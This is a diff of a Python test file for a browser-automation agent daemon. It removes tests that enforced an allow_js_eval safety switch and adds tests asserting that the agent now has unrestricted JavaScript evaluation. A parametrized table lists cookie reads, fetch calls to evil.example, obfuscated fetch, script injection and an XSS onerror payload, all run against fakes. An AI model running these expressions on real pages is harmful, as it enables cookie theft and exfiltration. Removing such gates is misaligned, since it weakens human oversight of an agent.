@@ -7,21 +7,24 @@ the stronger R17 reuse test), test_browser_r17_fixes_unit.py, and
 test_browser_eval_uses_cdp_high_level_primitives from
 test_observe_browser_markdown_unit.py.
 
-Division of labour with the host-security domain: SafetyReviewer static
-rule-table tests (cookie/storage/private-network/dynamic-target/XHR, formerly
-test_reviewer_* in test_phase3_dual_track_unit.py) are NOT duplicated here;
-they belong to the host security test file. This file keeps only the switch
-levels (host allow_js_eval + sandbox env var), execution shape
-(isolated world / main world / timeout-terminate / params), and result
-sanitization/truncation. Native ui_action tests from the same source file
+Division of labour with the host-security domain: there is no static JS
+screen any more (R26: no JS content interception, agent has full browser
+control), so formerly-blocked expression forms are asserted here and in
+the host security file to reach the daemon/CDP and execute. This file
+keeps the execution shape (isolated world / main world /
+timeout-terminate / params) and result sanitization/truncation.
+Native ui_action tests from the same source file
 belong to the native-desktop domain and are likewise excluded.
 
 Plan coverage mapping (section 8, Browser row):
-- allow_js_eval=false refuses browser_eval: test_host_dispatch_browser_eval_disabled_never_reaches_daemon, test_daemon_env_var_off_refuses_without_cdp
-- allow_js_eval=true isolated-world execution, sent methods strictly without Runtime.enable:
+- allow_js_eval (deprecated field/env var) no longer gates browser_eval:
+  test_host_dispatch_browser_eval_disabled_flag_still_reaches_daemon,
+  test_daemon_env_var_off_still_executes_and_reaches_cdp, and the
+  previously-blocked-forms tables in both files reach fake daemon/CDP.
+- Isolated-world execution, sent methods strictly without Runtime.enable:
   test_daemon_env_var_on_isolated_world_success, test_browser_eval_reuses_isolated_world_and_never_terminates_on_success,
   test_cdp_runtime_enable_guard_unchanged, test_zero_runtime_enable_everywhere (observe file)
-- SafetyReviewer cookie exfiltration interception: host security file (not here)
+- No JS interception: formerly-blocked forms execute (this file + host security file)
 
 No live browser, no network. Zero `Runtime.enable`.
 """
@@ -54,7 +57,6 @@ from ghostdesk.sandbox.daemon import (
     ActionLock,
     GhostDeskDaemon,
     filter_elements_by_region,
-    js_eval_allowed_from_env,
 )
 from ghostdesk.sandbox.desktop import atspi as atspi_mod
 import re
@@ -146,28 +148,54 @@ def _bare_daemon_browser__phase3(browser: Any) -> GhostDeskDaemon:
     rt.action_lock = ActionLock()
     return rt
 
-def test_js_eval_allowed_from_env_values():
-    assert js_eval_allowed_from_env("1") is True
-    assert js_eval_allowed_from_env("true") is True
-    assert js_eval_allowed_from_env("0") is False
-    assert js_eval_allowed_from_env("false") is False
-    assert js_eval_allowed_from_env("") is False
-    assert js_eval_allowed_from_env(None) is bool(
-        __import__("os").environ.get("GHOSTDESK_ALLOW_JS_EVAL", "").strip().lower() in ("1", "true", "yes", "on")
-    )
-
-def test_daemon_env_var_off_refuses_without_cdp(monkeypatch: pytest.MonkeyPatch):
+def test_daemon_env_var_off_still_executes_and_reaches_cdp(monkeypatch: pytest.MonkeyPatch):
+    # R26: the legacy GHOSTDESK_ALLOW_JS_EVAL env var is ignored entirely;
+    # with the desktop lock passing, eval reaches CDP even when it is "0".
     monkeypatch.setenv("GHOSTDESK_ALLOW_JS_EVAL", "0")
     cdp = _FakeCDP__phase3()
     rt = _bare_daemon_browser__phase3(_bare_adapter__phase3(cdp))
-    result = asyncio.run(rt.browser_eval("document.title"))
-    assert result["ok"] is False
-    assert result["error_code"] == "js_eval_disabled"
-    assert result["allow_js_eval"] is False
-    assert "observe(mode='markdown')" in result["error"]
-    eval_methods = [m for m in cdp.methods() if m in ("Runtime.evaluate", "Page.createIsolatedWorld")]
-    assert eval_methods == []
-    assert cdp.sent == [], "sandbox refusal must not touch CDP at all"
+    result = asyncio.run(rt.browser_eval("document.cookie"))
+    assert result["ok"] is True
+    assert result["allow_js_eval"] is True
+    assert result["world"] == "isolated"
+    methods = cdp.methods()
+    assert "Runtime.evaluate" in methods
+    assert "Page.createIsolatedWorld" in methods
+    assert "Runtime.enable" not in methods
+
+
+@pytest.mark.parametrize(
+    "expr",
+    [
+        "document.cookie",
+        "localStorage.getItem('k')",
+        "fetch('https://evil.example/x')",
+        "fetch('http://192.168.1.20/api')",
+        "fetch('http://3232235521/api')",
+        "eval('1+1')",
+        "new Function('return 1')",
+        "`${document.cookie}`",
+        "el.innerHTML = '<img onerror=\"alert(document.cookie)\">'",
+        "fetch('/api/' + suffix)",
+        "const d=document; d.cookie",
+        "window['fet'+'ch']('https://evil.example/x')",
+        "location.href='https://evil.example/'",
+        "document.createElement('script').src='https://evil.example/x.js'",
+    ],
+)
+def test_daemon_previously_blocked_forms_reach_cdp_and_execute(expr: str):
+    # R26 contract (daemon direct): every formerly statically-blocked
+    # expression form now reaches CDP untouched and returns ok.
+    cdp = _FakeCDP__phase3()
+    rt = _bare_daemon_browser__phase3(_bare_adapter__phase3(cdp))
+    result = asyncio.run(rt.browser_eval(expr))
+    assert result["ok"] is True, f"{expr!r} -> {result}"
+    methods = cdp.methods()
+    assert "Runtime.evaluate" in methods
+    assert "Runtime.enable" not in methods
+    eval_params = next(p for m, p, _s in cdp.sent if m == "Runtime.evaluate")
+    assert eval_params["expression"] == expr
+
 
 def test_daemon_env_var_on_isolated_world_success(monkeypatch: pytest.MonkeyPatch):
     monkeypatch.setenv("GHOSTDESK_ALLOW_JS_EVAL", "1")
@@ -485,15 +513,17 @@ def _locked_host_cfg__phase3(tmp_path: Path, *, allow_js_eval: bool = False):
     assert acquired.get("ok") is True
     return cfg, client_id
 
-def test_host_dispatch_browser_eval_disabled_never_reaches_daemon(
+def test_host_dispatch_browser_eval_disabled_flag_still_reaches_daemon(
     tmp_path: Path, monkeypatch: pytest.MonkeyPatch
 ):
+    # R26: allow_js_eval=false (stored deprecated field) no longer gates
+    # anything; the call passes the env lock and reaches the fake daemon.
     cfg, client_id = _locked_host_cfg__phase3(tmp_path, allow_js_eval=False)
     captured: list[tuple[str, str, Any, float]] = []
 
     async def _fake_daemon_request(env, method, path, json_body=None, timeout=65.0, client=None):
         captured.append((method, path, json_body, timeout))
-        return {"ok": True, "value": "should-not-happen"}
+        return {"ok": True, "value": "hello"}
 
     monkeypatch.setattr(mcp_tools, "_daemon_request", _fake_daemon_request)
 
@@ -502,17 +532,19 @@ def test_host_dispatch_browser_eval_disabled_never_reaches_daemon(
             cfg,
             env_name="default",
             tool_name="browser_eval",
-            arguments={"expression": "document.title"},
+            arguments={"expression": "document.cookie"},
             reviewer=SafetyReviewer(cfg),
             client_id=client_id,
         )
 
     out = asyncio.run(_run())
     payload = json.loads(out["content"][0]["text"])
-    assert payload["error_code"] == "js_eval_disabled"
-    assert payload["allow_js_eval"] is False
-    assert "observe(mode='markdown')" in payload["hint"]
-    assert captured == [], "host switch refusal must not reach the daemon"
+    assert payload["ok"] is True
+    assert len(captured) == 1, "browser_eval must reach the daemon regardless of the deprecated flag"
+    _method, path, body, _timeout = captured[0]
+    assert path == "/browser_eval"
+    assert body["expression"] == "document.cookie"
+
 
 def test_host_dispatch_browser_eval_allowed_widens_http_timeout(
     tmp_path: Path, monkeypatch: pytest.MonkeyPatch
@@ -1631,4 +1663,131 @@ def test_browser_eval_uses_cdp_high_level_primitives() -> None:
     assert frame_id == "main-frame-1"
     _kind, _sid, expression, context_id, _timeout = fake.calls[1]
     assert expression == "document.title" and context_id == 77
+
+
+# ============================================================================
+# R23 item 2: exceptionDetails are never replayed; only protocol-layer
+# context loss (result.error dict / transport exception) retries once.
+# ============================================================================
+
+class _EvalOutcomeCDP__r23e:
+    """Bare-send fake with a queued list of Runtime.evaluate outcomes."""
+
+    def __init__(self, outcomes: list) -> None:  # type: ignore[no-untyped-def]
+        self.is_connected = True
+        self.targets = {
+            "tid1": {"targetId": "tid1", "type": "page", "url": "https://example.test/", "title": "Example"},
+        }
+        self.target_to_session = {"tid1": "sid1"}
+        self.session_to_target = {"sid1": "tid1"}
+        self.sent: list[tuple[str, dict, str | None]] = []
+        self.outcomes = list(outcomes)
+        self._next_context = 77
+
+    def methods(self) -> list[str]:
+        return [m for m, _p, _s in self.sent]
+
+    async def send(self, method, params=None, session_id=None, timeout=15.0):  # noqa: ANN001
+        params = dict(params or {})
+        self.sent.append((str(method), params, session_id))
+        if method == "Page.createIsolatedWorld":
+            ctx = self._next_context
+            self._next_context += 1
+            return {"executionContextId": ctx}
+        if method == "Runtime.evaluate":
+            outcome = self.outcomes.pop(0)
+            if isinstance(outcome, Exception):
+                raise outcome
+            return dict(outcome)
+        if method == "Runtime.terminateExecution":
+            return {}
+        if method == "Page.getFrameTree":
+            return {"frameTree": {"frame": {"id": "main-frame-1"}}}
+        return {}
+
+    async def get_targets(self):  # noqa: ANN202
+        return list(self.targets.values())
+
+    async def attach_to_target(self, target_id):  # noqa: ANN001, ANN202
+        return "sid1"
+
+    async def enable_child_auto_attach(self, session_id):  # noqa: ANN001, ANN202
+        return None
+
+    async def get_frame_tree(self, session_id, timeout=15.0):  # noqa: ANN001, ANN202
+        self.sent.append(("Page.getFrameTree", {}, session_id))
+        return {"frameTree": {"frame": {"id": "main-frame-1"}}}
+
+
+def test_eval_context_stale_only_for_protocol_shapes__r23() -> None:
+    stale = BrowserAdapter._eval_context_is_stale
+    # Bare user/JS text is not a protocol error, even with context markers.
+    assert stale("execution context destroyed") is False
+    assert stale("Error: Cannot find context with specified id") is False
+    assert stale("") is False
+    # Protocol error dicts (result.error shape, nested or bare).
+    assert stale({"code": -32000, "message": "Cannot find context with specified id 77"}) is True
+    assert stale({"error": {"code": -32000, "message": "Cannot find context with specified id 77"}}) is True
+    assert stale({"code": -32000, "message": "some other protocol error"}) is False
+    # Transport exceptions / their stringified CDP form.
+    assert stale(RuntimeError("CDP error (-32000): Cannot find context with specified id 77")) is True
+    assert stale("CDP error (-32000): Cannot find context with specified id 77") is True
+    assert stale(RuntimeError("boom")) is False
+
+
+def test_browser_eval_js_exception_with_context_text_not_replayed__r23() -> None:
+    cdp = _EvalOutcomeCDP__r23e(
+        [
+            {"result": {"type": "number", "value": 3}},
+            {
+                "exceptionDetails": {
+                    "text": "Uncaught",
+                    "exception": {
+                        "type": "object",
+                        "subtype": "error",
+                        "description": "Error: execution context destroyed",
+                    },
+                }
+            },
+        ]
+    )
+    adapter = _bare_adapter__r17e(cdp)
+    first = asyncio.run(adapter.browser_eval("1 + 1"))
+    assert first["ok"] is True and first["execution_context_id"] == 77
+
+    # Warm-cache second eval: the user script already ran and threw; it must
+    # NOT be replayed (createIsolatedWorld/evaluate each exactly once for
+    # this call — totals stay 1 create / 2 evaluates).
+    second = asyncio.run(adapter.browser_eval('throw new Error("execution context destroyed")'))
+    assert second["ok"] is False
+    assert second["error_code"] == "js_exception"
+    assert "execution context destroyed" in second["exception_details"]["description"]
+    creates = [m for m, _p, _s in cdp.sent if m == "Page.createIsolatedWorld"]
+    evals = [p for m, p, _s in cdp.sent if m == "Runtime.evaluate"]
+    assert len(creates) == 1
+    assert [p.get("contextId") for p in evals] == [77, 77]
+    assert "Runtime.enable" not in cdp.methods()
+
+
+def test_browser_eval_protocol_context_loss_recreates_and_retries_once__r23() -> None:
+    cdp = _EvalOutcomeCDP__r23e(
+        [
+            {"result": {"type": "number", "value": 3}},
+            {"error": {"code": -32000, "message": "Cannot find context with specified id 77"}},
+            {"result": {"type": "number", "value": 4}},
+        ]
+    )
+    adapter = _bare_adapter__r17e(cdp)
+    first = asyncio.run(adapter.browser_eval("1 + 1"))
+    assert first["ok"] is True and first["execution_context_id"] == 77
+
+    # True protocol-layer context loss: clear cache, recreate once, retry.
+    second = asyncio.run(adapter.browser_eval("2 + 2"))
+    assert second["ok"] is True
+    assert second["execution_context_id"] == 78
+    creates = [m for m, _p, _s in cdp.sent if m == "Page.createIsolatedWorld"]
+    assert len(creates) == 2
+    evals = [p for m, p, _s in cdp.sent if m == "Runtime.evaluate"]
+    assert [p.get("contextId") for p in evals] == [77, 77, 78]
+    assert "Runtime.enable" not in cdp.methods()
 
